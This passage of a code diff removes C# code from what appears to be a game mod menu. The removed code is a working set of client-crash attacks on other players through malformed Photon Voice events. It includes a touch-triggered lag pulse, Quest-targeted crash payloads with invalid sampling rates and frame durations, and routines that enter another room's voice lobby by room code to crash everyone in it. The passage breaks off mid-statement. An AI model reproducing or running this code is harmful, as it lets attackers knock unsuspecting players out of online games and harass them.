-            {
-                onIdle = () =>
-                {
-                    if (GunLibrary.gunLocked)
-                    {
-                        GunLibrary.gunLocked = false;
-                        References.LocalRig.enabled = true;
-                    }
-                }
-            });
-        }
-
-        public static void SteamVoiceLagOnTouch()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-
-            VRRig local = References.LocalRig;
-            if (local == null)
-                return;
-
-            Transform lh = local.leftHandTransform;
-            Transform rh = local.rightHandTransform;
-            if (lh == null && rh == null)
-                return;
-
-            Vector3 lhp = lh != null ? lh.position : Vector3.zero;
-            Vector3 rhp = rh != null ? rh.position : Vector3.zero;
-            bool hasL = lh != null, hasR = rh != null;
-
-            float now = Time.unscaledTime;
-
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null)
-                    continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_lagTouchCooldown.TryGetValue(actor, out float next) && now < next)
-                    continue;
-                if (!Touching(rig, hasL, lhp, hasR, rhp))
-                    continue;
-                if (!IsSteamPlatform(rig))
-                    continue;
-                if (VoiceCrash.MainToVoiceActor(actor) <= 0)
-                    continue;
-
-                _lagTouchCooldown[actor] = now + 2f;
-                VoiceCrash.FireLagPulse(actor, LagBurst);
-            }
-        }
-
-        private static bool Touching(VRRig target, bool hasL, Vector3 lhp, bool hasR, Vector3 rhp)
-        {
-            Transform body = target.bodyTransform != null ? target.bodyTransform : target.transform;
-            Transform head = target.head != null ? target.head.rigTarget : null;
-            Transform tlh = target.leftHandTransform;
-            Transform trh = target.rightHandTransform;
-
-            if (InRange(hasL, lhp, hasR, rhp, body.position)) return true;
-            if (head != null && InRange(hasL, lhp, hasR, rhp, head.position)) return true;
-            if (tlh != null && InRange(hasL, lhp, hasR, rhp, tlh.position)) return true;
-            if (trh != null && InRange(hasL, lhp, hasR, rhp, trh.position)) return true;
-            return false;
-        }
-
-        private static bool InRange(bool hasL, Vector3 lhp, bool hasR, Vector3 rhp, Vector3 p)
-        {
-            return (hasL && (lhp - p).sqrMagnitude <= TouchRadiusSqr)
-                || (hasR && (rhp - p).sqrMagnitude <= TouchRadiusSqr);
-        }
-
-        public static void CrashRoomPrompt() => CrashRoom.Prompt();
-
-        public static void PromptWiretapCrash(WiretapCrashMode mode)
-        {
-            PromptText("What room's voice lobby should be crashed? You will not join their game.", () =>
-            {
-                string code = keyboardInput;
-                if (string.IsNullOrWhiteSpace(code))
-                {
-                    Notifications.SendFormat("red", "ERROR", "You must enter a room code.");
-                    return;
-                }
-                Coroutines.instance.StartCoroutine(WiretapCrashRoutine(code.Trim().ToUpper(), mode));
-            }, null, "Done", "Cancel");
-        }
-
-        private static IEnumerator WiretapCrashRoutine(string roomCode, WiretapCrashMode mode)
-        {
-            if (_wiretapCrashRunning)
-                yield break;
-            _wiretapCrashRunning = true;
-
-            PhotonVoiceNetwork voice = ManagerRegistry.PhotonVoiceNetwork;
-            if (voice?.Client == null)
-            {
-                Notifications.SendFormat("red", "ERROR", "The voice client is not available.");
-                _wiretapCrashRunning = false;
-                yield break;
-            }
-
-            if (voice.Client.LoadBalancingPeer.PeerState == PeerStateValue.Disconnected)
-            {
-                AppSettings settings = new AppSettings();
-                PhotonNetwork.PhotonServerSettings.AppSettings.CopyTo(settings);
-                if (!string.IsNullOrEmpty(PhotonNetwork.CloudRegion))
-                    settings.FixedRegion = PhotonNetwork.CloudRegion;
-
-                if (PhotonNetwork.AuthValues != null)
-                    voice.Client.AuthValues = PhotonNetwork.AuthValues.CopyTo(new AuthenticationValues());
-                voice.Client.AuthMode = PhotonNetwork.NetworkingClient.AuthMode;
-                voice.Client.EncryptionMode = PhotonNetwork.NetworkingClient.EncryptionMode;
-                voice.Client.SerializationProtocol = PhotonNetwork.NetworkingClient.SerializationProtocol;
-
-                voice.ConnectUsingSettings(settings);
-            }
-
-            float deadline = Time.time + 10f;
-            while (voice.ClientState != ClientState.ConnectedToMasterServer && voice.ClientState != ClientState.Joined && voice.ClientState != ClientState.Disconnected && Time.time < deadline)
-                yield return null;
-
-            if (voice.ClientState == ClientState.Disconnected)
-            {
-                Notifications.SendFormat("red", "ERROR", "Could not connect to the voice server.");
-                _wiretapCrashRunning = false;
-                yield break;
-            }
-
-            if (voice.Client.InRoom)
-            {
-                voice.Client.OpLeaveRoom(false);
-                deadline = Time.time + 10f;
-                while (voice.Client.InRoom && Time.time < deadline)
-                    yield return null;
-            }
-
-            deadline = Time.time + 10f;
-            while (voice.ClientState != ClientState.ConnectedToMasterServer && voice.ClientState != ClientState.Disconnected && Time.time < deadline)
-                yield return null;
-
-            string voiceRoomName = roomCode + PhotonVoiceNetwork.VoiceRoomNameSuffix;
-            if (voice.ClientState == ClientState.Disconnected || !voice.Client.OpJoinRoom(new EnterRoomParams { RoomName = voiceRoomName }))
-            {
-                Notifications.SendFormat("red", "ERROR", "Could not join that voice room. Check the code.");
-                _wiretapCrashRunning = false;
-                Coroutines.instance.StartCoroutine(RestoreVoice(voice));
-                yield break;
-            }
-
-            deadline = Time.time + 10f;
-            while (!voice.Client.InRoom && voice.ClientState != ClientState.Disconnected && Time.time < deadline)
-                yield return null;
-
-            if (!voice.Client.InRoom)
-            {
-                Notifications.SendFormat("red", "ERROR", "Could not join that voice room. Check the code.");
-                _wiretapCrashRunning = false;
-                Coroutines.instance.StartCoroutine(RestoreVoice(voice));
-                yield break;
-            }
-
-            Notifications.SendFormat("purple", "VOICE CRASH", $"Joined voice lobby of {roomCode}. Sending crash...");
-
-            yield return new WaitForSeconds(0.75f);
-
-            int me = voice.Client.LocalPlayer?.ActorNumber ?? -1;
-            List<int> actors = new List<int>();
-            Photon.Realtime.Room vr = voice.Client.CurrentRoom;
-            if (vr != null)
-                foreach (Player p in vr.Players.Values)
-                    if (p != null && p.ActorNumber != me)
-                        actors.Add(p.ActorNumber);
-
-            if (actors.Count == 0)
-            {
-                Notifications.SendFormat("yellow", "VOICE CRASH", "No players found in that voice lobby.");
-            }
-            else
-            {
-                int[] targets;
-                switch (mode)
-                {
-                    case WiretapCrashMode.Highest: targets = new[] { actors.Max() }; break;
-                    case WiretapCrashMode.Lowest: targets = new[] { actors.Min() }; break;
-                    default: targets = actors.ToArray(); break;
-                }
-
-                bool sent = false;
-                for (int i = 0; i < 5; i++)
-                {
-                    if (QuestCrash.FireBurstToActors(targets))
-                        sent = true;
-                    yield return new WaitForSeconds(0.15f);
-                }
-
-                if (sent)
-                    Notifications.SendFormat("green", "VOICE CRASH", $"Crashed {targets.Length} player(s) in {roomCode}.");
-                else
-                    Notifications.SendFormat("yellow", "VOICE CRASH", "No local voice stream available to crash with.");
-            }
-
-            _wiretapCrashRunning = false;
-            yield return RestoreVoice(voice);
-        }
-
-        private static IEnumerator RestoreVoice(PhotonVoiceNetwork voice)
-        {
-            if (voice?.Client == null)
-                yield break;
-
-            float deadline = Time.time + 15f;
-            while (Time.time < deadline && (voice.ClientState == ClientState.Joining || voice.ClientState == ClientState.JoiningLobby ||
-                   voice.ClientState == ClientState.ConnectingToMasterServer || voice.ClientState == ClientState.ConnectingToGameServer))
-                yield return null;
-
-            if (voice.Client.InRoom)
-            {
-                voice.Client.OpLeaveRoom(false);
-                while (voice.Client.InRoom && Time.time < deadline)
-                    yield return null;
-            }
-
-            if (PhotonNetwork.InRoom)
-            {
-                while (voice.ClientState != ClientState.ConnectedToMasterServer && voice.ClientState != ClientState.Disconnected && Time.time < deadline)
-                    yield return null;
-
-                if (voice.ClientState == ClientState.ConnectedToMasterServer)
-                    voice.Client.OpJoinOrCreateRoom(new EnterRoomParams
-                    {
-                        RoomName = PhotonNetwork.CurrentRoom.Name + PhotonVoiceNetwork.VoiceRoomNameSuffix,
-                        RoomOptions = new RoomOptions { IsVisible = false, PublishUserId = true }
-                    });
-            }
-            else if (voice.Client.IsConnected)
-                voice.Disconnect();
-        }
-
         #endregion
-
-    public static class VoiceCrash
-    {
-        public static int FrameDurationUs = int.MaxValue;
-
-        private static readonly Dictionary<int, int> _actorMap = new Dictionary<int, int>();
-        private static float _actorMapStamp;
-        private const float ActorMapTtl = 1.5f;
-
-        private static readonly Dictionary<int, int> _viewCache = new Dictionary<int, int>();
-        private static float _viewCacheStamp;
-        private const float ViewCacheTtl = 2f;
-
-        private static Codec[] _codecValues;
-
-        public static int MainToVoiceActor(int mainActor)
-        {
-            if (mainActor <= 0) return -1;
-
-            if (Time.realtimeSinceStartup - _actorMapStamp > ActorMapTtl)
-            {
-                RebuildActorMap();
-                _actorMapStamp = Time.realtimeSinceStartup;
-            }
-
-            return _actorMap.TryGetValue(mainActor, out int v) ? v : -1;
-        }
-
-        private static string NormNick(string s)
-        {
-            if (string.IsNullOrEmpty(s)) return "";
-            var sb = new StringBuilder(s.Length);
-            bool inTag = false;
-            foreach (char c in s)
-            {
-                if (c == '<') inTag = true;
-                else if (c == '>') inTag = false;
-                else if (!inTag && char.IsLetterOrDigit(c)) sb.Append(char.ToLowerInvariant(c));
-            }
-            return sb.ToString();
-        }
-
-        private static void RebuildActorMap()
-        {
-            _actorMap.Clear();
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance == null) return;
-
-            LoadBalancingTransport client = instance.Client;
-            Photon.Realtime.Room voiceRoom = client?.CurrentRoom;
-            Photon.Realtime.Room mainRoom = PhotonNetwork.CurrentRoom;
-            if (voiceRoom == null || mainRoom == null) return;
-
-            try
-            {
-                if (mainRoom.LoadBalancingClient.LocalPlayer != null && voiceRoom.LoadBalancingClient.LocalPlayer != null)
-                    _actorMap[mainRoom.LoadBalancingClient.LocalPlayer.ActorNumber] = voiceRoom.LoadBalancingClient.LocalPlayer.ActorNumber;
-            }
-            catch { }
-
-            var voiceNickToActor = new Dictionary<string, int>();
-            var dupeNicks = new HashSet<string>();
-            foreach (Player p in voiceRoom.Players.Values)
-            {
-                if (p == null) continue;
-                string nick = NormNick(p.NickName);
-                if (nick.Length == 0) continue;
-                if (voiceNickToActor.ContainsKey(nick)) dupeNicks.Add(nick);
-                else voiceNickToActor[nick] = p.ActorNumber;
-            }
-            foreach (Player p in mainRoom.Players.Values)
-            {
-                if (p == null || _actorMap.ContainsKey(p.ActorNumber)) continue;
-                string nick = NormNick(p.NickName);
-                if (nick.Length == 0 || dupeNicks.Contains(nick)) continue;
-                if (voiceNickToActor.TryGetValue(nick, out int va))
-                    _actorMap[p.ActorNumber] = va;
-            }
-
-            foreach (Player p in mainRoom.Players.Values)
-            {
-                if (p == null || _actorMap.ContainsKey(p.ActorNumber) || string.IsNullOrEmpty(p.UserId)) continue;
-                foreach (Player vp in voiceRoom.Players.Values)
-                {
-                    if (vp != null && p.UserId == vp.UserId)
-                    {
-                        _actorMap[p.ActorNumber] = vp.ActorNumber;
-                        break;
-                    }
-                }
-            }
-
-            try
-            {
-                foreach (RemoteVoiceInfo rvi in instance.VoiceClient.RemoteVoiceInfos)
-                {
-                    if (rvi == null) continue;
-                    if (!(rvi.Info.UserData is int viewId) || viewId <= 0) continue;
-                    PhotonView pv = PhotonView.Find(viewId);
-                    if (pv == null || pv.Owner == null) continue;
-                    int actor = pv.Owner.ActorNumber;
-                    if (actor > 0 && !_actorMap.ContainsKey(actor))
-                        _actorMap[actor] = rvi.PlayerId;
-                }
-            }
-            catch { }
-
-            var unmapped = new List<int>();
-            foreach (Player p in mainRoom.Players.Values)
-                if (p != null && !_actorMap.ContainsKey(p.ActorNumber)) unmapped.Add(p.ActorNumber);
-
-            var mappedVoice = new HashSet<int>(_actorMap.Values);
-            var unmappedVoice = new List<int>();
-            foreach (Player p in voiceRoom.Players.Values)
-                if (p != null && !mappedVoice.Contains(p.ActorNumber)) unmappedVoice.Add(p.ActorNumber);
-
-            if (unmapped.Count == 1 && unmappedVoice.Count == 1)
-                _actorMap[unmapped[0]] = unmappedVoice[0];
-        }
-
-        public static int FindViewForMainActor(int mainActor)
-        {
-            if (mainActor <= 0) return -1;
-
-            if (Time.realtimeSinceStartup - _viewCacheStamp > ViewCacheTtl)
-            {
-                _viewCache.Clear();
-                _viewCacheStamp = Time.realtimeSinceStartup;
-            }
-
-            if (_viewCache.TryGetValue(mainActor, out int cached)) return cached;
-
-            int best = -1;
-            try
-            {
-                foreach (PhotonView pv in PhotonNetwork.PhotonViewCollection)
-                {
-                    if (pv == null || pv.ViewID <= 0 || pv.Owner == null) continue;
-                    if (pv.Owner.ActorNumber != mainActor) continue;
-                    if (pv.GetComponent<PhotonVoiceView>() != null) { best = pv.ViewID; break; }
-                    if (best <= 0) best = pv.ViewID;
-                }
-            }
-            catch { }
-
-            _viewCache[mainActor] = best;
-            return best;
-        }
-
-        private static List<LocalVoice> LocalVoices(PhotonVoiceNetwork pvn)
-        {
-            try { return pvn.VoiceClient.LocalVoices.Where(v => v != null).ToList(); }
-            catch { return new List<LocalVoice>(); }
-        }
-
-        private static byte ChannelFor(Codec codec)
-        {
-            if (_codecValues == null) _codecValues = (Codec[])Enum.GetValues(typeof(Codec));
-            int idx = Array.IndexOf(_codecValues, codec);
-            return (byte)(1 + (idx < 0 ? 0 : idx));
-        }
-
-        private static byte FallbackId(LocalVoice v)
-        {
-            byte b = (byte)(v.ID + 137);
-            return b == 0 ? (byte)137 : b;
-        }
-
-        private static Dictionary<byte, object> BuildInfo(LocalVoice local, byte voiceId, int viewId)
-        {
-            VoiceInfo info = local.Info;
-            return new Dictionary<byte, object>
-            {
-                { 1, voiceId },
-                { 12, info.Codec },
-                { 2, info.SamplingRate },
-                { 3, info.Channels },
-                { 4, FrameDurationUs },
-                { 5, info.Bitrate },
-                { 6, info.Width },
-                { 7, info.Height },
-                { 8, info.FPS },
-                { 9, info.KeyFrameInt },
-                { 10, viewId },
-                { 11, local.EvNumber }
-            };
-        }
-
-        private sealed class CodecBatch
-        {
-            public byte Channel;
-            public object[] IdPayload;
-            public object[] InfoPayload;
-        }
-
-        private static List<CodecBatch> BuildBatches(List<LocalVoice> voices, int viewHint)
-        {
-            var batches = new List<CodecBatch>();
-            foreach (var group in voices.GroupBy(v => v.Info.Codec))
-            {
-                var list = group.ToList();
-
-                var ids = new List<byte>();
-                foreach (var v in list) { ids.Add(v.ID); ids.Add(FallbackId(v)); }
-
-                var infos = new List<object>();
-                foreach (var v in list)
-                {
-                    int ud = v.Info.UserData is int i ? i : -1;
-                    infos.Add(BuildInfo(v, v.ID, ud));
-                    if (viewHint > 0 && viewHint != ud)
-                        infos.Add(BuildInfo(v, v.ID, viewHint));
-                    infos.Add(BuildInfo(v, FallbackId(v), viewHint > 0 ? viewHint : ud));
-                }
-
-                batches.Add(new CodecBatch
-                {
-                    Channel = ChannelFor(group.Key),
-                    IdPayload = new object[] { (byte)0, (byte)2, ids.Distinct().ToArray() },
-                    InfoPayload = new object[] { (byte)0, (byte)1, infos.ToArray() }
-                });
-            }
-            return batches;
-        }
-
-        private static int[] AllVoiceTargets()
-        {
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client?.CurrentRoom == null) return null;
-
-            Photon.Realtime.Room room = instance.Client.CurrentRoom;
-            int me = instance.Client.LocalPlayer?.ActorNumber ?? -1;
-            var targets = new List<int>((int)room.PlayerCount);
-            foreach (Player p in room.Players.Values)
-                if (p != null && p.ActorNumber != me) targets.Add(p.ActorNumber);
-
-            return targets.Count > 0 ? targets.ToArray() : null;
-        }
-
-        public static void FireBurst(int targetMainActor, int count)
-        {
-            if (count <= 0) return;
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client == null || !instance.Client.InRoom) return;
-
-            int[] targets;
-            int viewHint;
-            if (targetMainActor == 0)
-            {
-                targets = AllVoiceTargets();
-                if (targets == null) return;
-                viewHint = -1;
-            }
-            else
-            {
-                int voiceActor = MainToVoiceActor(targetMainActor);
-                if (voiceActor <= 0) return;
-                targets = new[] { voiceActor };
-                viewHint = FindViewForMainActor(targetMainActor);
-            }
-
-            List<LocalVoice> voices = LocalVoices(instance);
-            if (voices.Count == 0) return;
-
-            List<CodecBatch> batches = BuildBatches(voices, viewHint);
-            if (batches.Count == 0) return;
-
-            LoadBalancingTransport transport = instance.Client;
-            var opts = new RaiseEventOptions { TargetActors = targets };
-
-            for (int i = 0; i < count; i++)
-            {
-                foreach (var batch in batches)
-                {
-                    var send = new SendOptions { Reliability = true, Channel = batch.Channel };
-                    try
-                    {
-                        transport.OpRaiseEvent(202, batch.IdPayload, opts, send);
-                        transport.OpRaiseEvent(202, batch.InfoPayload, opts, send);
-                    }
-                    catch { return; }
-                }
-            }
-
-            try { transport.LoadBalancingPeer.SendOutgoingCommands(); } catch { }
-        }
-
-        public static bool FireBurstToActors(int[] voiceTargets, int count)
-        {
-            if (count <= 0 || voiceTargets == null || voiceTargets.Length == 0) return false;
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client == null || !instance.Client.InRoom) return false;
-
-            List<LocalVoice> voices = LocalVoices(instance);
-            if (voices.Count == 0) return false;
-
-            List<CodecBatch> batches = BuildBatches(voices, -1);
-            if (batches.Count == 0) return false;
-
-            LoadBalancingTransport transport = instance.Client;
-            var opts = new RaiseEventOptions { TargetActors = voiceTargets };
-
-            for (int i = 0; i < count; i++)
-            {
-                foreach (var batch in batches)
-                {
-                    var send = new SendOptions { Reliability = true, Channel = batch.Channel };
-                    try
-                    {
-                        transport.OpRaiseEvent(202, batch.IdPayload, opts, send);
-                        transport.OpRaiseEvent(202, batch.InfoPayload, opts, send);
-                    }
-                    catch { return false; }
-                }
-            }
-
-            try { transport.LoadBalancingPeer.SendOutgoingCommands(); } catch { }
-            return true;
-        }
-
-        public static void FireLagPulse(int targetMainActor, int count)
-        {
-            if (count <= 0) return;
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client == null || !instance.Client.InRoom) return;
-
-            int[] targets;
-            int viewHint;
-            if (targetMainActor == 0)
-            {
-                targets = AllVoiceTargets();
-                if (targets == null) return;
-                viewHint = -1;
-            }
-            else
-            {
-                int voiceActor = MainToVoiceActor(targetMainActor);
-                if (voiceActor <= 0) return;
-                targets = new[] { voiceActor };
-                viewHint = FindViewForMainActor(targetMainActor);
-            }
-
-            List<LocalVoice> voices = LocalVoices(instance);
-            if (voices.Count == 0) return;
-
-            LocalVoice v = voices[0];
-            int ud = v.Info.UserData is int i ? i : -1;
-            int view = viewHint > 0 ? viewHint : ud;
-
-            VoiceInfo info = v.Info;
-            var infoDict = new Dictionary<byte, object>
-            {
-                { 1, v.ID },
-                { 12, info.Codec },
-                { 2, info.SamplingRate },
-                { 3, info.Channels },
-                { 4, 20000 },
-                { 5, info.Bitrate },
-                { 6, info.Width },
-                { 7, info.Height },
-                { 8, info.FPS },
-                { 9, info.KeyFrameInt },
-                { 10, view },
-                { 11, v.EvNumber }
-            };
-
-            object[] idPayload = new object[] { (byte)0, (byte)2, new byte[] { v.ID } };
-            object[] infoPayload = new object[] { (byte)0, (byte)1, new object[] { infoDict } };
-
-            LoadBalancingTransport transport = instance.Client;
-            var opts = new RaiseEventOptions { TargetActors = targets };
-            byte channel = ChannelFor(info.Codec);
-
-            for (int n = 0; n < count; n++)
-            {
-                var send = new SendOptions { Reliability = true, Channel = channel };
-                try
-                {
-                    transport.OpRaiseEvent(202, idPayload, opts, send);
-                    transport.OpRaiseEvent(202, infoPayload, opts, send);
-                }
-                catch { return; }
-            }
-
-            try { transport.LoadBalancingPeer.SendOutgoingCommands(); } catch { }
-        }
-    }
-
-    public static class QuestCrash
-    {
-        private const int QuestSamplingRate = -1073741816;
-        private const int QuestFrameDurationUs = -1000000;
-        private const int QuestChannels = 1;
-        private const int QuestBitrate = 20000;
-        private const float CrashRetryAfter = 10f;
-
-        private static readonly Dictionary<int, float> _crashedAt = new Dictionary<int, float>();
-
-        private static Recorder _recorder;
-        private static bool _recorderWasRecording;
-        private static bool _recorderStopped;
-
-
-        private static int LocalVoiceViewId()
-        {
-            try
-            {
-                VRRig rig = References.LocalRig;
-                if (rig != null && rig.myPhotonVoiceView != null)
-                {
-                    PhotonView view = rig.myPhotonVoiceView.GetComponent<PhotonView>();
-                    if (view != null && view.ViewID > 0) return view.ViewID;
-                }
-            }
-            catch { }
-            return 0;
-        }
-
-        private static void StopRecorder(PhotonVoiceNetwork instance)
-        {
-            try
-            {
-                if (_recorder == null) _recorder = instance.PrimaryRecorder;
-                if (_recorder == null) return;
-                if (!_recorderStopped)
-                {
-                    _recorderWasRecording = _recorder.IsRecording;
-                    _recorderStopped = true;
-                }
-                _recorder.AutoStart = false;
-                if (_recorder.IsRecording) _recorder.StopRecording();
-            }
-            catch { }
-        }
-
-        private static void RestoreRecorderLater()
-        {
-            try { Coroutines.instance.StartCoroutine(RestoreRecorder()); } catch { }
-        }
-
-        private static IEnumerator RestoreRecorder()
-        {
-            yield return new WaitForSeconds(1.5f);
-            try
-            {
-                if (_recorder != null && _recorderWasRecording && !_recorder.IsRecording)
-                {
-                    _recorder.AutoStart = true;
-                    _recorder.StartRecording();
-                }
-            }
-            catch { }
-            finally { _recorderStopped = false; }
-        }
-        private static Dictionary<byte, object> BuildQuestInfo(byte voiceId, int viewId, byte ev)
-        {
-            return new Dictionary<byte, object>
-            {
-                { 1, voiceId },
-                { 12, Codec.AudioOpus },
-                { 2, QuestSamplingRate },
-                { 3, QuestChannels },
-                { 4, QuestFrameDurationUs },
-                { 5, QuestBitrate },
-                { 6, 0 },
-                { 7, 0 },
-                { 8, 0 },
-                { 9, 0 },
-                { 10, viewId },
-                { 11, ev }
-            };
-        }
-
-        private static int[] AllVoiceTargets()
-        {
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client?.CurrentRoom == null) return null;
-
-            Photon.Realtime.Room room = instance.Client.CurrentRoom;
-            int me = instance.Client.LocalPlayer?.ActorNumber ?? -1;
-            var targets = new List<int>((int)room.PlayerCount);
-            foreach (Player p in room.Players.Values)
-                if (p != null && p.ActorNumber != me) targets.Add(p.ActorNumber);
-
-            return targets.Count > 0 ? targets.ToArray() : null;
-        }
-
-        public static void FireBurst(int targetMainActor, int count)
-        {
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client == null || !instance.Client.InRoom) return;
-
-            int[] targets;
-            if (targetMainActor == 0)
-            {
-                targets = AllVoiceTargets();
-                if (targets == null) return;
-            }
-            else
-            {
-                int va = VoiceCrash.MainToVoiceActor(targetMainActor);
-                if (va <= 0) return;
-                targets = new[] { va };
-            }
-
-            float now = Time.realtimeSinceStartup;
-            var fresh = new List<int>(targets.Length);
-            foreach (int t in targets)
-            {
-                if (_crashedAt.TryGetValue(t, out float at) && now - at < CrashRetryAfter) continue;
-                _crashedAt[t] = now;
-                fresh.Add(t);
-            }
-            if (fresh.Count == 0) return;
-
-            List<LocalVoice> voices;
-            try { voices = instance.VoiceClient.LocalVoices.Where(v => v != null).ToList(); }
-            catch { return; }
-            if (voices.Count == 0) return;
-
-            LocalVoice local = voices[0];
-            int viewId = LocalVoiceViewId();
-            if (viewId <= 0 && local.Info.UserData is int ud) viewId = ud;
-            if (viewId <= 0) return;
-
-            StopRecorder(instance);
-
-            LoadBalancingTransport transport = instance.Client;
-            var opts = new RaiseEventOptions { TargetActors = fresh.ToArray() };
-            byte[] allIds = new byte[256];
-            for (int i = 0; i < 256; i++) allIds[i] = (byte)i;
-            object[] removePayload = { (byte)0, (byte)2, allIds };
-            object[] infoPayload = { (byte)0, (byte)1, new object[] { BuildQuestInfo(local.ID, viewId, local.EvNumber) } };
-            try
-            {
-                transport.OpRaiseEvent(202, removePayload, opts, SendOptions.SendReliable);
-                transport.OpRaiseEvent(202, infoPayload, opts, SendOptions.SendReliable);
-            }
-            catch { }
-
-            try { transport.LoadBalancingPeer.SendOutgoingCommands(); } catch { }
-            RestoreRecorderLater();
-        }
-
-        public static bool FireBurstToActors(int[] voiceTargets)
-        {
-            if (voiceTargets == null || voiceTargets.Length == 0) return false;
-            PhotonVoiceNetwork instance = PhotonVoiceNetwork.Instance;
-            if (instance?.Client == null || !instance.Client.InRoom) return false;
-
-            List<LocalVoice> voices;
-            try { voices = instance.VoiceClient.LocalVoices.Where(v => v != null).ToList(); }
-            catch { return false; }
-            if (voices.Count == 0) return false;
-
-            LocalVoice local = voices[0];
-            int viewId = LocalVoiceViewId();
-            if (viewId <= 0 && local.Info.UserData is int ud) viewId = ud;
-            if (viewId <= 0) return false;
-
-            StopRecorder(instance);
-
-            LoadBalancingTransport transport = instance.Client;
-            var opts = new RaiseEventOptions { TargetActors = voiceTargets };
-            byte[] allIds = new byte[256];
-            for (int i = 0; i < 256; i++) allIds[i] = (byte)i;
-            object[] removePayload = { (byte)0, (byte)2, allIds };
-            object[] infoPayload = { (byte)0, (byte)1, new object[] { BuildQuestInfo(local.ID, viewId, local.EvNumber) } };
-            try
-            {
-                transport.OpRaiseEvent(202, removePayload, opts, SendOptions.SendReliable);
-                transport.OpRaiseEvent(202, infoPayload, opts, SendOptions.SendReliable);
-            }
-            catch { return false; }
-
-            try { transport.LoadBalancingPeer.SendOutgoingCommands(); } catch { }
-            RestoreRecorderLater();
-            return true;
-        }
-    }
-
-    public static class CrashRoom
-    {
-        private const byte VoiceEventCode = 202;
-        private const int JoinRoomOperation = 226;
-        private const int SprayWindow = 200;
-        private const int SprayBatch = 8;
-
-        private static readonly int[][] Bombs =
-        {
-            new[] { 0, 16000, 2000000, 20000, 16000 },
-            new[] { 1, 16000, 200000, 20000, 16000 },
-            new[] { 2, 16000, 2, int.MaxValue, 16000 },
-            new[] { 3, 16000, 2, int.MaxValue, 16000 },
-            new[] { 4, 16000, 6000000, 20000, 16000 },
-            new[] { 5, 16000, 2, int.MaxValue, 16000 }
-        };
-
-        private static bool _running;
-
-        public static void Prompt()
-        {
-            iiMenu.Frontend.Prompts.PromptText(
-                "What room should be crashed? You will not join their game.",
-                () =>
-                {
-                    string code = iiMenu.Frontend.Keyboard.keyboardInput;
-                    if (string.IsNullOrWhiteSpace(code))
-                    {
-                        Notifications.SendFormat("red", "ERROR", "You must enter a room code.");
-                        return;
-                    }
-
-                    Coroutines.instance.StartCoroutine(CrashRoutine(code.Trim().ToUpperInvariant()));
-                }, null, "Done", "Cancel");
-        }
-
-        private static IEnumerator CrashRoutine(string roomCode)
-        {
-            if (_running)
-            {
-                Notifications.SendFormat("yellow", "CRASH ROOM", "A room crash is already running.");
-                yield break;
-            }
-
-            string suffix = PhotonVoiceNetwork.VoiceRoomNameSuffix;
-            if (roomCode.EndsWith(suffix))
-                roomCode = roomCode.Substring(0, roomCode.Length - suffix.Length);
-
-            AuthenticationValues auth = null;
-            try { auth = PhotonNetwork.AuthValues?.CopyTo(new AuthenticationValues()); } catch { }
-
-            if (auth == null)
-            {
-                Notifications.SendFormat("red", "ERROR", "Photon auth is not ready. Join any room once, then try again.");
-                yield break;
-            }
-
-            _running = true;
-
-            int localViewId = GetLocalVoiceViewId();
-
-            PhotonVoiceNetwork voice = null;
-            bool touchedVoice = false;
-            bool prevAutoConnect = true;
-            bool prevAutoLeave = true;
-            bool rejoinVoice = false;
-
-            if (PhotonNetwork.InRoom)
-            {
-                voice = ManagerRegistry.PhotonVoiceNetwork;
-                if (voice != null && voice.Client != null)
-                {
-                    prevAutoConnect = voice.AutoConnectAndJoin;
-                    prevAutoLeave = voice.AutoLeaveAndDisconnect;
-                    touchedVoice = true;
-
-                    try
-                    {
-                        voice.AutoConnectAndJoin = false;
-                        voice.AutoLeaveAndDisconnect = false;
-
-                        if (voice.Client.State != ClientState.Disconnected)
-                        {
-                            rejoinVoice = true;
-                            voice.Client.Disconnect();
-                        }
-                    }
-                    catch { }
-
-                    if (rejoinVoice)
-                    {
-                        float voiceDeadline = Time.time + 5f;
-                        while (voice != null && voice.Client != null &&
-                               voice.Client.State != ClientState.Disconnected && Time.time < voiceDeadline)
-                            yield return null;
-                    }
-                }
-            }
-
-            LoadBalancingTransport bot = null;
-            string joinedRegion = null;
-
-            foreach (string region in BuildRegions())
-            {
-                bot = new LoadBalancingTransport();
-                bot.ClientType = ClientAppType.Voice;
-                bot.AuthValues = auth;
-
-                try { bot.SerializationProtocol = PhotonNetwork.NetworkingClient.SerializationProtocol; } catch { }
-                try { bot.EncryptionMode = PhotonNetwork.NetworkingClient.EncryptionMode; } catch { }
-                try { bot.AuthMode = PhotonNetwork.NetworkingClient.AuthMode; } catch { }
-
-                AppSettings baseSettings = PhotonNetwork.PhotonServerSettings.AppSettings;
-                AppSettings settings = new AppSettings
-                {
-                    AppIdRealtime = baseSettings.AppIdRealtime,
-                    AppIdVoice = string.IsNullOrEmpty(baseSettings.AppIdVoice) ? baseSettings.AppIdRealtime : baseSettings.AppIdVoice,
-                    AppVersion = baseSettings.AppVersion,
-                    FixedRegion = region,
-                    UseNameServer = baseSettings.UseNameServer
-                };
-
-                bool joinFailed = false;
-                bot.OpResponseReceived += (OperationResponse response) =>
-                {
-                    if (response.OperationCode == JoinRoomOperation && response.ReturnCode != 0)
-                        joinFailed = true;
-                };
-
-                bool started = false;
-                try { bot.ConnectUsingSettings(settings); started = true; } catch { }
-
-                bool connected = false;
-                if (started)
-                {
-                    float deadline = Time.time + 8f;
-                    while (bot != null && bot.State != ClientState.ConnectedToMasterServer &&
-                           bot.State != ClientState.Disconnected && Time.time < deadline)
-                    {
-                        bot.Service();
-                        yield return null;
-                    }
-
-                    connected = bot != null && bot.State == ClientState.ConnectedToMasterServer;
-                }
-
-                if (!connected)
-                {
-                    DisposeBot(bot);
-                    bot = null;
-                    continue;
-                }
-
-                try { bot.OpJoinRoom(new EnterRoomParams { RoomName = roomCode + suffix }); }
-                catch { }
-
-                float joinDeadline = Time.time + 8f;
-                while (bot != null && !bot.InRoom && !joinFailed &&
